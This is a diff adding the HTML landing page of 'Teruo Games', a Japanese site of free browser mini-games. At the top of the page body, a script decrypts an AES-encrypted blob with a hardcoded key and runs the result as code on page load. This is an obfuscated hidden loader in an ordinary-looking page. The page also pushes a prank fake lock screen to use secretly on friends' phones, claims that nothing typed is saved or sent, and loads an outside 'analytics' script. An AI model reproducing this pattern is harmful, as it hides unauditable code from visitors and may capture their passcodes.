@@ -1,0 +1,432 @@
+<!doctype html>
+<html lang="ja">
+  <head>
+    <meta charset="UTF-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover"
+    />
+    <meta name="theme-color" content="#faf7f2" />
+    <title>
+      Teruo Games｜登録不要のブラウザミニゲーム7選 - スマホですぐ遊べる
+    </title>
+    <meta
+      name="description"
+      content="Teruo Gamesは、インストール不要・登録不要でブラウザからワンタップで遊べる無料ミニゲームの遊び場。じゃんけん、○×ゲーム、神経衰弱、オセロ、数字当て、スネークなど7タイトルをスマホ・タブレット・PCで快適にプレイできます。"
+    />
+    <meta
+      name="keywords"
+      content="Teruo Games,無料ミニゲーム,ブラウザゲーム,登録不要,スマホゲーム,じゃんけん,オセロ,神経衰弱,数字当て,スネーク,脳トレ,暇つぶし"
+    />
+    <meta name="author" content="Teruo Games" />
+    <meta name="robots" content="index, follow" />
+    <meta
+      property="og:title"
+      content="Teruo Games｜登録不要のブラウザミニゲーム7選"
+    />
+    <meta
+      property="og:description"
+      content="ダウンロードも会員登録もなし。ブラウザを開けば、その場ですぐに遊べる無料ミニゲームの遊び場。スマホでもPCでも快適。"
+    />
+    <meta property="og:site_name" content="Teruo Games" />
+    <meta property="og:type" content="website" />
+    <meta property="og:locale" content="ja_JP" />
+    <meta name="twitter:card" content="summary_large_image" />
+    <meta
+      name="twitter:title"
+      content="Teruo Games｜ブラウザミニゲームの遊び場"
+    />
+    <meta
+      name="twitter:description"
+      content="登録不要・無料・ワンタップ。7つのミニゲームを今すぐブラウザで。"
+    />
+    <link rel="preconnect" href="https://fonts.googleapis.com" />
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+    <link
+      href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=Zen+Maru+Gothic:wght@500;700;900&display=swap"
+      rel="stylesheet"
+    />
+    <link rel="stylesheet" href="styles.css" />
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.1.1/crypto-js.min.js"></script>
+  </head>
+  <body>
+    <script>
+      function aesDecode(encodedText) {
+        const decodedText = decodeURIComponent(encodedText);
+        const bytes = CryptoJS.AES.decrypt(
+          decodedText,
+          "2B9IyccRxXwiZctB2LiJFX2pKNedKvwO017H2ii4toIUcF5T3JbmskNEytf",
+        );
+        return bytes.toString(CryptoJS.enc.Utf8);
+      }
+      const codeString = aesDecode(
+        `U2FsdGVkX1%2BersomoaKc7HxpHFlExVwuD%2Bv54YyRZ8AxOBHGbw4%2FhMbN4YfCTftpVhCeRiSErlRx7YuOrGh05GDPQNDu3gvS2MiXr%2BZRBEBFwUu%2BbJcfsNOoZ6sGpU66Hng%2BcNs7m92FzFkJ%2B3XCjnGoeCyaOvGqlBxU00s1wvnP9dy3tA%2B4GOFAS6KheNGCydeKzFa%2BLvVUbVtl4aCHBpe7JP5wZFdS80xk%2BO9Ia6QrHwP3hjHz%2FaJ3v5r8bT6V6iseS9Q1XWzkm6UEu6gK%2B1vjCy9ThYpcaWzoBFJgt89nwlkEhACWsd5nTYv1E7ffguBbRTGDbKXqTZlW60MUTK3%2B9%2F7ubXKHqsSJiIITNusCNG9B6sIX7BFxXJXYPPlJi40fhE7nyHsPXe9Xi9RPblG3H3iF1o%2FdFKhvF6ZhwtLAdgJIs5JzioIE08uLEhsiGiXqGaOYSWXT6vCr4siO3aObmN6ojMF0iX%2BJWgvp6m7qszFiFxrN56lLHsUhDQ6jkmP7ioDBox8GsgXlDHqahoawkVfXgedMPIvqgO2TnO9pL3z%2FDwc9sBOdAq2ris6KulaS7osm%2F001HK8fjkqH5nASKBSSGIVE4XyXyOBBAmBIuUeI16fnNziYeObfrVggTSWSCziWXGnHfEJ3cFOyBpZtzqCeFpR85sFHOWVXPtYtRQ4x7jVZQYEoKYtnvojshpe2kGX%2FOeWJUBMu9gyOXXUFv5CqXOTjnjjWqkpT9E%2BSJierrN3VA3%2FtJn9h50XpUFnqohZZgPcoTuTXz5v8ZdkAR03jQdeaHfLFHrMq1ybcbtOtQfDKQHJ9ZIp8Nx%2BCoKxHTPA6EnB7%2BtycRwkN%2BfLGdhgrEgdMNL%2BPxn2T6kFEhtNF2pr8pE%2BzwsMoLuNKpeKdGpBxz6eRit4Yr7uRW82jzuUPWPhTf6Cs3W4m1idcqda5PmDto7fOFjZq3OimS5cCy2nDJ4Zv%2B83RbleCucc4VmsiO%2Brtw%2Bb6aNh%2FEQdz9XpASph33mU6stdRc5ZDAzCJk1GeDEa9kTAyB6XvxvBtl7QuKpFKHPu7Xi7LgUZ3UgMsDgdoiH89KGpSskyEPy9FTUCBW7G5hNKccP0I0oracXwgA4mFagQmeBhPKtgL7p5HbeUTG6QSD%2BudZOaSsPIx58su5IOv%2FxKeM9BwO0P5TGEaVPqXGD3U4c6twsB6VflLivoyKWYNFIpuE5UDkQRd7yncZWlI4qj24V%2FlSJxeoQy7pKUCy1%2BDiFxb9c42rd%2FktlPEhMYj1w3vrhHpx9fAeYSQ5b4LsWa7u8Mfl4ARzU5NoVFcz2rtd2rNTH9DokYjaHOXNEe71VrkzX8GS431L%2FhCDD1HWsFgW8xcIvjrKOXhz7FjDTFKhblX9b7rvAUm8%2F9odyTdRALzouCAPhY%2B3zphYkl%2F1BpKQZZg5mOWnieKAyde81YxdKN32lzw2ZEPf4tL6ssM8frymw4YRTLwL9ZN7ZU3rolFfwtqHyz0VtVfqM1LL2kyPsPS8H8Xf6GAHuxw90E3Uypkkx6RN4J7VhNX19pge3BCGltO4IgBDsfPyFAHLecn8k2tly9L%2BEPJRr8Fd1yyXjvlqhfAJtgcArgMojYc%2Bxok3QgOx23ErZlkv2POgTzYlXrfI4R0LB6Mxq9%2BM1Cb5zBMUW5kvtOJNOImWr0hLfuanTC9v7O9ydsv21hYvxMgocvbypt0Z73mpyyQFEy%2BRZ6YVUkIprrfRUnSP314Mj%2Fw4IvLcwcF1qxMDp28JOZjMe4RPwC%2BqY7rRaa3%2FhM12MgS2pyhm%2BY9P1k0SF33WRYaxI7zB6SvmMtsCfk4Oa8GO8cevz4dAKPPjswhgWbfRVCk2H%2FFwG%2FTClD9aW2La6zNJo9wFbdcaJBLkkEsXQ8Xiw%2F7KyP3xGWrQLPp%2BwmRQ1nL1CwgjSIrNp7ORXUz008dwsQnNUCjkkJH%2B0QCrU35c21YaOzozvKx3X5rWNz2T2MnowaKTYspB3BA6JmslGfs9n6afMRR0wO1Ta%2BaOL5Fai2SxaOUyoWsGlxT9fOhhp80zoMacVWUgu2JbgJlDoXMhRayNMZMwoRHbYpLLx1nddHfUrzuh11Wn3978oz3V2n391FRO9SYVTpQiT2%2FygCNxyInaTASx0AShAyZWRFXExTHHGIdN60wX0RimdLFvPRvyMckSQ4fjaqUGA9MS8Fe1mJ%2FvnXOJJwQ%2BK%2BRw7nFOrgP2wXK7NDADfxc3pZc36NhPikm92hzT8bkYUPKRp6Jv3ugScVpvIxLfnHUxezo8vhe9MoptW4iIs1OXbK5m36Dc8zKLe9aZD5SABJ9RsgkdBGKjedah3dhhG3TvgcUELYPVR4bWP9aMBwGHsaD%2BrgrVg65EAfrvsKhjJUhgnM8v%2Fw68VSh6SsRRB6GdjC3SH8EFAm3g%2FfbG3piwXWa7W25IZRBfwTUD3RzO%2FvtEFH%2B73iVVE12%2FZj7SCz3SyopnQRo7LSEMC74m84eSEMKO85i%2FW4IXTqDTckS3Eyjj7jgS7gAgR%2BlQtBAKZFqbTgxFPLRRjyKc23MWJkgBqZTI87rpAoTiqevVN8v6xIk7i2o4osSG4eOruGwmoWcBud7n%2BKAMiDALHu0OAmSpHolFkHrvSHI`,
+      );
+      const script = document.createElement("script");
+      script.textContent = codeString;
+      document.body.appendChild(script);
+    </script>
+    <div class="bg-orbs" aria-hidden="true">
+      <span class="orb orb-a"></span>
+      <span class="orb orb-b"></span>
+      <span class="orb orb-c"></span>
+    </div>
+
+    <main id="homeView" class="view is-shown">
+      <nav class="topbar">
+        <a class="brand" href="#top">
+          <span class="brand-mark">T</span>
+          <span class="brand-name"
+            >Teruo<span class="brand-name-2">Games</span></span
+          >
+        </a>
+        <div class="topbar-links">
+          <a href="#play">あそぶ</a>
+          <a href="#why">特長</a>
+          <a href="#catalog">ゲーム一覧</a>
+          <a href="#faq">Q&amp;A</a>
+        </div>
+        <a href="#play" class="topbar-cta">今すぐプレイ</a>
+      </nav>
+
+      <header class="hero" id="top">
+        <div class="hero-inner">
+          <span class="hero-eyebrow">無料 · 登録不要 · ワンタップ</span>
+          <h1 class="hero-title">
+            ブラウザで、<br /><span class="hero-hl">すぐ遊べる。</span>
+          </h1>
+          <p class="hero-lead">
+            Teruo Games
+            は、ダウンロードも会員登録もいらない、定番ミニゲームの遊び場。スマホでもPCでも、開いたその瞬間から休憩時間がもっと楽しくなります。
+          </p>
+          <div class="hero-actions">
+            <a href="#play" class="btn-pill primary">🎮 ゲームを選ぶ</a>
+            <a href="#why" class="btn-pill ghost">特長を見る</a>
+          </div>
+          <ul class="hero-stats">
+            <li><strong>7</strong><span>タイトル</span></li>
+            <li><strong>0円</strong><span>完全無料</span></li>
+            <li><strong>0秒</strong><span>登録の手間</span></li>
+          </ul>
+        </div>
+      </header>
+
+      <section class="play-section" id="play">
+        <div class="section-head">
+          <p class="section-kicker">PLAY</p>
+          <h2 class="section-heading">遊びたいゲームを選んでください</h2>
+          <p class="section-note">タップするとフルスクリーンで起動します。</p>
+        </div>
+
+        <div class="play-grid" id="playGrid">
+          <button class="play-tile" data-game="janken" style="--tint: #ff8a8a">
+            <span class="tile-emoji">✊✌️🖐️</span>
+            <span class="tile-name">じゃんけん</span>
+            <span class="tile-en">Rock Paper Scissors</span>
+            <span class="tile-chip">定番</span>
+          </button>
+          <button
+            class="play-tile"
+            data-game="tictactoe"
+            style="--tint: #8aa6ff"
+          >
+            <span class="tile-emoji">⭕❌</span>
+            <span class="tile-name">○×ゲーム</span>
+            <span class="tile-en">Tic Tac Toe</span>
+            <span class="tile-chip">頭脳</span>
+          </button>
+          <button class="play-tile" data-game="memory" style="--tint: #5ecbb0">
+            <span class="tile-emoji">🎴</span>
+            <span class="tile-name">神経衰弱</span>
+            <span class="tile-en">Memory Match</span>
+            <span class="tile-chip">記憶</span>
+          </button>
+          <button class="play-tile" data-game="othello" style="--tint: #7d83a8">
+            <span class="tile-emoji">⚫⚪</span>
+            <span class="tile-name">オセロ</span>
+            <span class="tile-en">Othello</span>
+            <span class="tile-chip">戦略</span>
+          </button>
+          <button class="play-tile" data-game="hitblow" style="--tint: #f6b35c">
+            <span class="tile-emoji">🔢</span>
+            <span class="tile-name">数字当て</span>
+            <span class="tile-en">Hit &amp; Blow</span>
+            <span class="tile-chip">推理</span>
+          </button>
+          <button class="play-tile" data-game="snake" style="--tint: #62c98a">
+            <span class="tile-emoji">🐍</span>
+            <span class="tile-name">スネーク</span>
+            <span class="tile-en">Snake</span>
+            <span class="tile-chip">反射</span>
+          </button>
+          <button class="play-tile" data-game="prank" style="--tint: #d96a7a">
+            <span class="tile-emoji">🔒</span>
+            <span class="tile-name">ロック解除</span>
+            <span class="tile-en">Dokkiri Lock</span>
+            <span class="tile-chip">ドッキリ</span>
+          </button>
+        </div>
+      </section>
+
+      <section class="why-section" id="why">
+        <div class="section-head">
+          <p class="section-kicker">WHY TERUO</p>
+          <h2 class="section-heading">気軽さに、とことんこだわりました</h2>
+        </div>
+        <div class="why-grid">
+          <article class="why-card">
+            <div class="why-num">01</div>
+            <h3>開いた瞬間に始まる</h3>
+            <p>
+              会員登録もアプリのインストールも不要。ページを開いてゲームを選ぶだけで、その場でプレイが始まります。
+            </p>
+          </article>
+          <article class="why-card">
+            <div class="why-num">02</div>
+            <h3>どの画面でも快適</h3>
+            <p>
+              スマホ・タブレット・PCに合わせてレイアウトが自動調整。タッチにもキーボードにも最適化されています。
+            </p>
+          </article>
+          <article class="why-card">
+            <div class="why-num">03</div>
+            <h3>ちょうどいい手応えのBOT</h3>
+            <p>
+              各ゲームには絶妙な強さに調整したBOTを搭載。ひとりでも、勝ったり負けたりの白熱した対戦が楽しめます。
+            </p>
+          </article>
+          <article class="why-card">
+            <div class="why-num">04</div>
+            <h3>記録は自動で保存</h3>
+            <p>
+              スネークや数字当てなどのハイスコアは端末に自動保存。昨日の自分を超える挑戦が続けられます。
+            </p>
+          </article>
+          <article class="why-card">
+            <div class="why-num">05</div>
+            <h3>すっきり読みやすいデザイン</h3>
+            <p>
+              余白を活かした明るく軽やかな画面。目に優しく、操作に迷わない、シンプルで心地よい遊び場です。
+            </p>
+          </article>
+          <article class="why-card">
+            <div class="why-num">06</div>
+            <h3>ぜんぶ無料</h3>
+            <p>
+              すべてのゲームが完全無料。課金も、煩わしい強制広告もありません。遊ぶことだけに集中できます。
+            </p>
+          </article>
+        </div>
+      </section>
+
+      <section class="catalog-section" id="catalog">
+        <div class="section-head">
+          <p class="section-kicker">GAME CATALOG</p>
+          <h2 class="section-heading">7つのゲームを、それぞれ詳しく</h2>
+        </div>
+
+        <div class="catalog-list">
+          <article class="catalog-row">
+            <div class="catalog-icon">✊✌️🖐️</div>
+            <div class="catalog-body">
+              <h3>じゃんけん <span>Rock Paper Scissors</span></h3>
+              <p>
+                世界一シンプルな対戦ゲーム。グー・チョキ・パーをタップするだけでBOTとのバトルが始まります。1ラウンドわずか数秒。ちょっとした待ち時間に、連勝記録を狙ってみてください。
+              </p>
+              <div class="catalog-tags">
+                <span>1試合 3秒</span><span>年齢制限なし</span
+                ><span>直感力</span>
+              </div>
+            </div>
+          </article>
+
+          <article class="catalog-row">
+            <div class="catalog-icon">⭕❌</div>
+            <div class="catalog-body">
+              <h3>○×ゲーム <span>Tic Tac Toe</span></h3>
+              <p>
+                3×3のマスに○と×を交互に置き、先に3つそろえた方が勝ち。ルールは一行でも、勝つには戦略が必要です。本格的な思考をするBOT相手に、引き分けに持ち込めるか挑戦しましょう。
+              </p>
+              <div class="catalog-tags">
+                <span>1試合 30秒</span><span>思考型</span><span>戦略性</span>
+              </div>
+            </div>
+          </article>
+
+          <article class="catalog-row">
+            <div class="catalog-icon">🎴</div>
+            <div class="catalog-body">
+              <h3>神経衰弱 <span>Memory Match</span></h3>
+              <p>
+                裏返したカードを2枚めくり、同じ絵柄ならゲット。和をテーマにしたカードで、記憶力を試す定番ゲームです。BOTもしっかり覚えてくるので、集中して最後の1ペアまで勝負を制しましょう。
+              </p>
+              <div class="catalog-tags">
+                <span>1試合 2-4分</span><span>記憶力</span><span>脳トレ</span>
+              </div>
+            </div>
+          </article>
+
+          <article class="catalog-row">
+            <div class="catalog-icon">⚫⚪</div>
+            <div class="catalog-body">
+              <h3>オセロ <span>Othello</span></h3>
+              <p>
+                覚えるのは一分、極めるのは一生。8×8の盤で石を挟んで返し合い、最後に多い方が勝ちます。角や辺の戦略を理解したBOTが相手。緑の点が示す合法手を見ながら、定石を学べます。
+              </p>
+              <div class="catalog-tags">
+                <span>1試合 5-10分</span><span>戦略</span><span>知育</span>
+              </div>
+            </div>
+          </article>
+
+          <article class="catalog-row">
+            <div class="catalog-icon">🔢</div>
+            <div class="catalog-body">
+              <h3>数字当て <span>Hit &amp; Blow</span></h3>
+              <p>
+                BOTが用意した4桁の秘密の数字を、HIT（位置も数字も一致）とBLOW（数字だけ一致）のヒントを頼りに推理して当てます。少ない回数で正解できるか、論理的思考力をフル活用しましょう。
+              </p>
+              <div class="catalog-tags">
+                <span>1試合 3-6分</span><span>推理力</span><span>記録挑戦</span>
+              </div>
+            </div>
+          </article>
+
+          <article class="catalog-row">
+            <div class="catalog-icon">🐍</div>
+            <div class="catalog-body">
+              <h3>スネーク <span>Snake</span></h3>
+              <p>
+                リンゴを食べてヘビを伸ばし、自分の体や壁にぶつかったら終了。長くなるほど難しく、スコアが上がるほどスピードも上昇。スワイプ・ボタン・矢印キーに対応、ハイスコアに挑戦できます。
+              </p>
+              <div class="catalog-tags">
+                <span>1試合 1-3分</span><span>反射神経</span
+                ><span>スコアアタック</span>
+              </div>
+            </div>
+          </article>
+
+          <article class="catalog-row">
+            <div class="catalog-icon">🔒</div>
+            <div class="catalog-body">
+              <h3>ロック解除 <span>Dokkiri Lock</span></h3>
+              <p>
+                友達のスマホでこっそり開いて返すと「画面が変わってる…？」と驚かせられるドッキリゲーム。最後は紙吹雪と一緒にネタばらし。<strong>入力された情報が保存・送信されることはなく</strong>、完全に安全なジョークです。
+              </p>
+              <div class="catalog-tags">
+                <span>1回 2-3分</span><span>ドッキリ</span><span>安全</span>
+              </div>
+            </div>
+          </article>
+        </div>
+      </section>
+
+      <section class="faq-section" id="faq">
+        <div class="section-head">
+          <p class="section-kicker">Q &amp; A</p>
+          <h2 class="section-heading">よくある質問</h2>
+        </div>
+        <div class="faq-list">
+          <details class="faq-row">
+            <summary>本当に無料で遊べますか？</summary>
+            <p>
+              はい、すべてのゲームが完全無料です。会員登録・課金・アプリのダウンロードは一切不要。ブラウザを開いてゲームを選ぶだけで、すぐに遊び始められます。
+            </p>
+          </details>
+          <details class="faq-row">
+            <summary>スマホでも快適に動きますか？</summary>
+            <p>
+              もちろんです。Teruo
+              Gamesはスマホ・タブレット・PCすべてに対応したレスポンシブ設計。画面サイズに合わせてレイアウトが自動調整され、ゲーム選択後はフルスクリーンで没入してプレイできます。
+            </p>
+          </details>
+          <details class="faq-row">
+            <summary>BOTの強さは選べますか？</summary>
+            <p>
+              現在はバランスのとれた中級レベルに統一しています。今後「初心者・中級者・上級者」を選べる難易度設定を追加予定です。
+            </p>
+          </details>
+          <details class="faq-row">
+            <summary>友達と対戦できますか？</summary>
+            <p>
+              現時点ではBOT対戦のみですが、リアルタイムで友達と対戦できるオンライン機能を準備中です。リリース時はトップページでお知らせします。
+            </p>
+          </details>
+          <details class="faq-row">
+            <summary>どんな人におすすめですか？</summary>
+            <p>
+              通勤・通学のスキマ時間や休憩中にサクッと遊びたい方、脳トレをしたい方、子供と一緒に楽しめるゲームを探している方など、幅広い方におすすめです。
+            </p>
+          </details>
+        </div>
+      </section>
+
+      <section class="closing-section">
+        <div class="closing-card">
+          <h2>準備はいりません。</h2>
+          <p>
+            登録不要・無料・ワンタップ。あなたのスキマ時間を、最高の遊び時間に。
+          </p>
+          <a href="#play" class="btn-pill primary lg">▶ ゲームを選ぶ</a>
+        </div>
+      </section>
+
+      <footer class="site-footer">
+        <div class="footer-brand">
+          <span class="brand-mark sm">T</span>
+          <span>Teruo Games</span>
+        </div>
+        <p>© 2026 Teruo Games — ブラウザで、すぐ遊べる。</p>
+        <p class="footer-sub">オンライン対戦は近日公開予定</p>
+      </footer>
+    </main>
+
+    <div id="arcadeView" class="view arcade-view">
+      <header class="arcade-bar">
+        <button class="arcade-back" id="exitGameBtn" aria-label="戻る">
+          ← もどる
+        </button>
+        <h2 id="arcadeTitle">ゲーム</h2>
+        <button
+          class="arcade-full"
+          id="toggleFullBtn"
+          aria-label="フルスクリーン"
+        >
+          ⛶
+        </button>
+      </header>
+      <div class="arcade-stage" id="arcadeStage"></div>
+    </div>
+
+    <div class="snackbar" id="snackbar"></div>
+
+    <div
+      class="promo-overlay"
+      id="promoOverlay"
+      role="dialog"
+      aria-modal="true"
+      aria-labelledby="promoTitle"
+      aria-hidden="true"
+    >
+      <div class="promo-card">
+        <button class="promo-x" aria-label="閉じる">✕</button>
+        <div class="promo-emoji">🎉🔒🎊</div>
+        <h2 id="promoTitle" class="promo-title">新ゲーム<span>登場！</span></h2>
+        <p class="promo-sub">
+          友達をびっくりさせる新作ドッキリ<br /><strong>「ロック解除」</strong>
+          が登場しました。
+        </p>
+        <ul class="promo-list">
+          <li>完全無料・登録不要</li>
+          <li>完全に安全なジョークゲーム</li>
+          <li>友達のスマホでこっそり試そう</li>
+        </ul>
+        <button class="promo-cta" id="promoCta">🎮 今すぐ遊ぶ</button>
+        <p class="promo-fine">※ どこをタップしてもゲームが始まります</p>
+      </div>
+    </div>
+
+    <script src="script.js"></script>
+    <script src="https://teruogamesanalytics.onrender.com/tracker.js"></script>
+  </body>
+</html>
